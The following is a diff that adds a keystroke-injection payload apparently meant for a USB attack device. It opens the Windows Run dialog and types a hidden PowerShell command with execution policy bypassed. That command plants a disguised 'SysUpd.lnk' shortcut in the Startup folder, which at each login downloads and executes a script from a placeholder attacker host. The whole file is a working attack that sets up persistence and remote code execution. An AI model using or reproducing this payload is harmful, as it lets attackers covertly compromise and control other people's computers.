@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$s=New-Object -Com
+STRING  WScript.Shell;$l=$s.CreateShortcut("$env:APPDATA\Microsoft\Windows\Start
+STRING  Menu\Programs\Startup\SysUpd.lnk");$l.TargetPath='powershell.exe';$l.Arguments='-w hidden -nop
+STRING  -ep bypass -c IEX((New-Object
+STRING  Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))';$l.WindowStyle=7;$l.Save()"
+ENTER
